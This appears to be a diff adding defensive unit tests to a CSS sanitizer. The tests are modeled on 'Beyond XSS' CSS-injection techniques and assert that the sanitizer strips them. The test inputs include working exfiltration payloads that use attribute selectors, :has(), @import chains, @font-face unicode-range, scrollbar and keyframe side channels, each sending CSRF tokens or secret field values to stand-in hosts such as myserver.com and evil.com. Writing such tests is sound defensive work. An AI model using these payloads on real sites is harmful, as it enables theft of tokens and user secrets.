@@ -440,3 +440,334 @@ describe("edge cases", () => {
     expect(result).toContain("color: red");
   });
 });
+
+// Attack vectors from "Beyond XSS" Ch3: CSS Injection (Part 1 & 2)
+// https://aszx87410.github.io/beyond-xss/en/ch3/css-injection/
+// https://aszx87410.github.io/beyond-xss/en/ch3/css-injection-2/
+describe("beyond-xss ch3 attack vectors", () => {
+  describe("Part 1: attribute selector + url() exfiltration", () => {
+    test("blocks attribute selector + background url() exfiltration", () => {
+      const input = `
+        input[name="secret"][value^="a"] { background: url(https://myserver.com?q=a) }
+        input[name="secret"][value^="b"] { background: url(https://myserver.com?q=b) }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+      expect(result).toContain('input[name="secret"][value^="a"]');
+    });
+
+    test("blocks url() with javascript: protocol in background", () => {
+      const input = '.x { background: url("javascript:alert(1)"); }';
+      expect(sanitizeCSS(input)).toBe(".x {}");
+    });
+
+    test("blocks suffix selector + url() exfiltration", () => {
+      const input = 'input[name="secret"][value$="a"] { background: url(https://evil.com?a) }';
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("evil.com");
+    });
+
+    test("blocks contains selector + url() exfiltration", () => {
+      const input = 'input[name="secret"][value*="a"] { background: url(https://evil.com?a) }';
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+    });
+  });
+
+  describe("Part 1: :has() selector exfiltration", () => {
+    test("blocks :has() + url() exfiltration from hidden inputs", () => {
+      const input =
+        'form:has(input[name="csrf-token"][value^="a"]){ background: url(https://example.com?q=a) }';
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("example.com");
+      expect(result).toContain(":has(");
+    });
+
+    test("blocks :has() targeting meta tags", () => {
+      const input =
+        'html:has(meta[name="csrf-token"][content^="a"]) { background: url(https://example.com?q=a); }';
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("example.com");
+    });
+  });
+
+  describe("Part 1: making hidden elements visible + url()", () => {
+    test("blocks meta display:block + url() exfiltration", () => {
+      const input = `
+        head, meta { display: block; }
+        meta[name="csrf-token"][content^="a"] { background: url(https://example.com?q=a); }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).toContain("display: block");
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("example.com");
+    });
+
+    test("preserves attr() in content (no external request)", () => {
+      const input = "meta:before { content: attr(content); }";
+      const result = sanitizeCSS(input);
+      expect(result).toContain("attr(content)");
+    });
+
+    test("blocks url() even when combined with attr()", () => {
+      const input = ".x { content: attr(data-x) url(https://evil.com); }";
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).toContain("attr(data-x)");
+    });
+  });
+
+  describe("Part 1: sibling selector + url() exfiltration", () => {
+    test("blocks + sibling selector + url() exfiltration", () => {
+      const input =
+        'input[name="csrf-token"][value^="a"] + input { background: url(https://example.com?q=a) }';
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("example.com");
+    });
+  });
+
+  describe("Part 2: @import chaining for dynamic style loading", () => {
+    test("blocks @import url() chaining", () => {
+      const input = "@import url(https://myserver.com/start?len=8)";
+      expect(sanitizeCSS(input)).toBe("");
+    });
+
+    test("blocks multiple @import chain entries", () => {
+      const input = `
+        @import url(https://myserver.com/payload?len=1)
+        @import url(https://myserver.com/payload?len=2)
+        @import url(https://myserver.com/payload?len=3)
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).toBe("");
+    });
+
+    test("blocks @import with string URL (no url() function)", () => {
+      expect(sanitizeCSS('@import "https://myserver.com/payload";')).toBe("");
+    });
+
+    test("blocks @import wrapped in style tags context", () => {
+      const input = "@import url(https://myserver.com/payload?len=1)";
+      expect(sanitizeCSS(input)).toBe("");
+    });
+  });
+
+  describe("Part 2: @font-face unicode-range exfiltration", () => {
+    test("strips url() from @font-face src, blocking font load", () => {
+      const input = `
+        @font-face {
+          font-family: "f1";
+          src: url(https://myserver.com?q=1);
+          unicode-range: U+31;
+        }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).toContain("@font-face");
+      expect(result).toContain('font-family: "f1"');
+      expect(result).toContain("unicode-range: U+31");
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+      expect(result).not.toContain("src:");
+    });
+
+    test("strips url() from @font-face with multiple font definitions", () => {
+      const input = `
+        @font-face { font-family: "f1"; src: url(https://myserver.com?q=1); unicode-range: U+31; }
+        @font-face { font-family: "fa"; src: url(https://myserver.com?q=a); unicode-range: U+61; }
+        div { font-family: f1, fa; }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+      expect(result).toContain("font-family: f1, fa");
+    });
+
+    test("preserves local() in @font-face src (no external request)", () => {
+      const input = `@font-face { font-family: "fa"; src: local('Comic Sans MS'); unicode-range: U+41; }`;
+      const result = sanitizeCSS(input);
+      expect(result).toContain("local('Comic Sans MS')");
+      expect(result).not.toContain("url(");
+    });
+  });
+
+  describe("Part 2: font height difference + scrollbar url()", () => {
+    test("blocks scrollbar background url() exfiltration", () => {
+      const input = `
+        div::-webkit-scrollbar:vertical {
+          background: url(https://myserver.com?q=a);
+        }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+      expect(result).toContain("div::-webkit-scrollbar:vertical");
+    });
+
+    test("blocks scrollbar url() with var() wrapper", () => {
+      const input = `
+        div { --leak: url(http://myserver.com?C); }
+        div::-webkit-scrollbar:vertical { background: var(--leak); }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+      expect(result).toContain("var(--leak)");
+    });
+
+    test("preserves local() font for height attack but blocks url() exfil", () => {
+      const input = `
+        @font-face {
+          font-family: "fa";
+          src: local('Comic Sans MS');
+          unicode-range: U+41;
+        }
+        div {
+          font-size: 30px;
+          height: 40px;
+          width: 100px;
+          font-family: fa, "Courier New";
+          overflow-y: auto;
+        }
+        div::-webkit-scrollbar:vertical {
+          background: url(https://myserver.com?q=a);
+        }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).toContain("local('Comic Sans MS')");
+      expect(result).toContain("overflow-y: auto");
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+    });
+  });
+
+  describe("Part 2: ligature + scrollbar exfiltration", () => {
+    test("blocks @font-face url() for ligature font loading", () => {
+      const input = `
+        @font-face {
+          font-family: "hack";
+          src: url(https://myserver.com/font.woff);
+        }
+        script {
+          display: block;
+          font-family: "hack";
+          overflow-x: auto;
+          width: 500px;
+        }
+        script::-webkit-scrollbar {
+          background: url(https://myserver.com?leak);
+        }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+      expect(result).toContain("display: block");
+      expect(result).toContain('font-family: "hack"');
+    });
+
+    test("blocks script content display + scrollbar url() exfiltration", () => {
+      const input = `
+        head, script { display: block; }
+        script { font-family: "hack"; overflow-x: auto; width: 500px; }
+        script::-webkit-scrollbar { background: url(https://evil.com?data); }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).toContain("display: block");
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("evil.com");
+    });
+  });
+
+  describe("Part 2: nested url() inside other functions", () => {
+    test("strips url() nested inside image-set()", () => {
+      const input = ".x { background: image-set(url(https://evil.com) 1x); }";
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("evil.com");
+      expect(result).toContain("image-set(");
+    });
+
+    test("strips multiple url() nested inside image-set()", () => {
+      const input = ".x { background: image-set(url(https://a.com) 1x, url(https://b.com) 2x); }";
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("a.com");
+      expect(result).not.toContain("b.com");
+    });
+
+    test("strips expression() nested inside other functions", () => {
+      const input = ".x { width: calc(expression(alert(1)) + 10px); }";
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("expression(");
+      expect(result).not.toContain("alert");
+    });
+
+    test("strips url() nested deeply inside functions", () => {
+      const input = ".x { background: foo(bar(url(https://evil.com))); }";
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("evil.com");
+    });
+
+    test("preserves non-dangerous nested functions like calc(var())", () => {
+      const input = ".x { width: calc(var(--w) + 10px); }";
+      const result = sanitizeCSS(input);
+      expect(result).toContain("calc(var(--w) + 10px)");
+    });
+  });
+
+  describe("Part 2: combined real-world attack scenarios", () => {
+    test("blocks HackMD-style CSRF token exfiltration", () => {
+      const input = `
+        head, meta { display: block; }
+        meta[name="csrf-token"][content^="a"] { background: url(https://b.myserver.com/leak?q=a) }
+        meta[name="csrf-token"][content^="b"] { background: url(https://b.myserver.com/leak?q=b) }
+        meta[name="csrf-token"][content^="c"] { background: url(https://b.myserver.com/leak?q=c) }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver.com");
+      expect(result).toContain("display: block");
+    });
+
+    test("blocks prefix + suffix dual exfiltration", () => {
+      const input = `
+        input[name="secret"][value^="a"] { background: url(https://b.myserver.com/leak?q=a) }
+        input[name="secret"][value$="a"] { border-background: url(https://b.myserver2.com/suffix?q=a) }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver");
+    });
+
+    test("blocks full @import chain + url() exfiltration combo", () => {
+      const input = `
+        @import url(https://myserver.com/start?len=8)
+        input[name="secret"][value^="a"] { background: url(https://b.myserver.com/leak?q=a) }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("@import");
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("myserver");
+    });
+
+    test("blocks CSS animation-based exfiltration with url() keyframes", () => {
+      const input = `
+        @keyframes leak {
+          0% { background: url(https://evil.com?c=0); }
+          100% { background: url(https://evil.com?c=1); }
+        }
+        div { animation: leak 1s; }
+      `;
+      const result = sanitizeCSS(input);
+      expect(result).not.toContain("url(");
+      expect(result).not.toContain("evil.com");
+      expect(result).toContain("@keyframes");
+      expect(result).toContain("animation: leak 1s");
+    });
+  });
+});
